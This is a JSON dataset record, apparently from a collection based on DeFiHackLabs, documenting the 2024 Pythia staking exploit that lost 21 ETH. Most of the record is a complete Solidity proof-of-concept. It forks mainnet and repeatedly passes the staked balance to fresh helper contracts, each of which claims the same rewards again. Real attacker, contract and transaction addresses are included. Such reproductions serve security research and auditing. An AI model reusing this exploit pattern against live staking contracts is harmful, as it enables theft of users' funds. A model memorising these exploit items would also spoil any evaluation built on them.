@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240902_pythia",
+  "slug": "pythia_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "Pythia",
+  "attack_date": "2024-09-02",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Pythia - Logic Flaw - Lost: 21 ETH - Lost: 21 ETH",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 21 ETH\n// Attacker : https://etherscan.io/address/0xd861e6f1760d014d6ee6428cf7f7d732563c74c0\n// Attack Contract : https://etherscan.io/address/0x542533536e314180e1b9f00b2c046f6282eb3647\n// Vulnerable Contract : https://etherscan.io/address/0xe2910b29252F97bb6F3Cc5E66BfA0551821C7461\n// Attack Tx : https://etherscan.io/tx/0x7e19f8edb1f1666322113f15d7674593950ac94bbc25d2aff96adabdcae0a6c3\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xe2910b29252F97bb6F3Cc5E66BfA0551821C7461#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/QuillAudits_AI/status/1830976830607892649\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant PYTHIA_STAKING = 0xe2910b29252F97bb6F3Cc5E66BfA0551821C7461;\naddress constant PYTHIA_TOKEN = 0x66149ab384Cc066FB9E6bC140F1378D1015045E9;\naddress constant UNISWAP_V2_ROUTER = 0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D;\naddress constant WETH_ADDR = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;\n\ncontract Pythia is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 20667429 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = PYTHIA_STAKING;\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        vm.deal(address(this), 1 ether);\n        AttackContract attackContract = new AttackContract();\n        attackContract.stake{value: 0.5 ether}();\n\n        attackContract.claimRewards();\n    }\n}\n\ncontract AttackContract {\n    address attacker;\n    constructor() {\n        attacker = msg.sender;\n    }\n    function stake() payable public {\n        uint256 amountOutMin = 10 * 1e18;\n        address[] memory path = new address[](2);\n        path[0] = WETH_ADDR;\n        path[1] = PYTHIA_TOKEN;\n        IUniswapV2Router(payable(UNISWAP_V2_ROUTER)).swapExactETHForTokensSupportingFeeOnTransferTokens{value: 0.5 ether}(amountOutMin, path, address(this), block.timestamp);\n        IERC20 pythia = IERC20(PYTHIA_TOKEN);\n        uint256 bal = pythia.balanceOf(address(this));\n\n        pythia.approve(PYTHIA_STAKING, type(uint256).max);\n        IPythiaStaking(PYTHIA_STAKING).stake(bal);\n    }\n\n    function claimRewards() public {\n        IPythiaStaking spythia = IPythiaStaking(PYTHIA_STAKING);\n        IERC20 pythia = IERC20(PYTHIA_TOKEN);\n        \n        for (uint256 i = 0; i < 30; i++) {\n            uint256 stakeBal = spythia.balanceOf(address(this));\n            Helper helper = new Helper();\n\n            spythia.transfer(address(helper), stakeBal);\n            helper.attack();\n\n            uint256 bal = pythia.balanceOf(address(this));\n            spythia.stake(bal);\n        }\n        spythia.transfer(attacker, spythia.balanceOf(address(this)));\n    }\n}\n\ncontract Helper {\n    function attack() public {\n        IPythiaStaking spythia = IPythiaStaking(PYTHIA_STAKING);\n        IERC20 pythia = IERC20(PYTHIA_TOKEN);\n        // uint256 bal = pythia.balanceOf(address(this));\n        uint256 stakeBal = spythia.balanceOf(address(this));\n\n        spythia.claimRewards();\n\n        uint256 bal = pythia.balanceOf(address(this));\n        pythia.transfer(msg.sender, bal);\n\n        spythia.transfer(msg.sender, stakeBal);\n    }\n\n}\n\ninterface IPythiaStaking is IERC20 {\n    function stake(uint256 amount) external;\n    function claimRewards() external;\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-09/Pythia_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "21 ETH"
+  }
+}
